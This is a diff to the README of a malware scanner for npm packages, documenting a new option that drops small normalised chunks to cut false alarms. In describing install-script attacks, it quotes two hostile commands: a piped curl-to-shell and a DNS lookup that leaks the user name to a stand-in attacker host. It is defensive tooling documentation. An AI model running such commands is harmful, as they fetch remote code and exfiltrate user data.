@@ -148,7 +148,7 @@ docker run --rm --network none -v "$PWD/refs:/refs:ro" -v "$PWD/samples:/work:ro
 ### Run a scan
 
 ```bash
-build/packguard [--mode known|new] [-j threads] [-p candidates] [-m bytes] [-b 0|1] \
+build/packguard [--mode known|new] [-j threads] [-p candidates] [-m bytes] [-M bytes] [-b 0|1] \
                 [-c 0|1|2] [-n 0|1] [-e 0|1|2] [-x 0|1] [-t threshold] [-s script_threshold] \
                 [-u norm_threshold] [-B benign_dir] [-q candidates] [-g margin] [-G norm_margin] \
                 [-k groups] [-o report.json | -d report_dir] \
@@ -157,10 +157,11 @@ build/packguard [--mode known|new] [-j threads] [-p candidates] [-m bytes] [-b 0
 
 | Option | Meaning |
 |---|---|
-| `--mode` | `known` (v6): raw + normalised views, CDC on the normalised view, payload files and repeat collapsing, thresholds 0.70 raw / 0.65 normalised / 0.50 install scripts and, with `-B`, benign margins 0.10 / 0.07 and benign prefilter `-q 64`. `new`: raw NCD plus behavioural primitives, no normalised view, at 0.50. Options after `--mode` override it. |
+| `--mode` | `known` (v6): raw + normalised views, CDC on the normalised view, payload files and repeat collapsing, thresholds 0.70 raw / 0.65 normalised / 0.50 install scripts and, with `-B`, benign margins 0.10 / 0.07 and benign prefilter `-q 64`, and normalised chunks under 256 bytes left out (`-M 256`, since v11). `new`: raw NCD plus behavioural primitives, no normalised view, at 0.50. Options after `--mode` override it. |
 | `-j` | Worker threads, started once per run (default: all logical processors) |
 | `-p` | LZJD prefilter: run NCD only on this many most similar reference chunks per chunk (default 256; `0` scores every reference, the exact brute-force mode) |
 | `-m` | Leave JavaScript chunks shorter than this many bytes out of the package score (default 256; `0` scores every chunk) |
+| `-M` | Leave normalised-view chunks shorter than this many bytes out of the verdict and the normalised score (default 0, every chunk; 256 in `--mode known`) |
 | `-b` | Drop reference chunks that hold only a compiled module stub (default `1`; `0` keeps every reference chunk) |
 | `-c` | Chunking: `0` fixed 8 KB windows, `1` content-defined chunks in both views, `2` content-defined chunks in the normalised view only (default `0`) |
 | `-n` | Also score a normalised JavaScript view and report `score_raw`, `score_normalized`, `score_view` and `normalized_match` (default `0`) |
@@ -206,7 +207,7 @@ The C scanner must be built first and either be on `PATH` as `packguard` (`packg
 
 **Install scripts.** Many malicious packages carry their whole attack in `package.json`, as a `preinstall`, `install` or `postinstall` command (`curl … | sh`, `nslookup $(whoami).attacker.example`). The scanner reads the `package.json` at the package root, keeps only those three commands, one per line, and scores that text like any other file (it appears as `package.json` in the report). A `package.json` deeper in the package is skipped, since npm never runs its scripts. Reference sets keep no `package.json`; they store the same text as `install_scripts.txt`, which the scanner reads whole.
 
-**Tiny chunks.** Short JavaScript files are mostly compiled-TypeScript stubs and other boilerplate; they caused half of the benign false alarms in the v2 test. Chunks under `-m` bytes (default 256) are still scored and still appear in `chunks` with their text and match, but they are marked `"ignored": true` and do not set the package score. Install-script chunks are never ignored, whatever their size. If every chunk of a package is an ignored JavaScript chunk, the largest one sets the score and the report adds `"low_confidence": true`, so every package still has a score for stage 2.
+**Tiny chunks.** Short JavaScript files are mostly compiled-TypeScript stubs and other boilerplate; they caused half of the benign false alarms in the v2 test. Chunks under `-m` bytes (default 256) are still scored and still appear in `chunks` with their text and match, but they are marked `"ignored": true` and do not set the package score. Install-script chunks are never ignored, whatever their size. If every chunk of a package is an ignored JavaScript chunk, the largest one sets the score and the report adds `"low_confidence": true`, so every package still has a score for stage 2. Normalised-view chunks under `-M` bytes (256 in `--mode known`) are marked `"ignored": true` in `normalized_chunks` the same way and counted in `ignored_small_norm_chunks`; they never set the verdict or `score_normalized`, and there is no fallback for them, since the raw view still scores the package. In v10 they caused half of the benign false alarms (`experiments/v11/`).
 
 **Boilerplate references.** Compiled packages often contain re-export stubs: `"use strict"`, a TypeScript helper, an `__esModule` marker and `__exportStar(require(...), exports)` lines, with no code of their own. Malware packages carry the same stubs, so a benign package that re-exports a library looks similar. `-b` drops reference chunks that contain nothing else (see `is_boilerplate()` in `src/boilerplate.c`); `-b 0` keeps them for ablation.
 
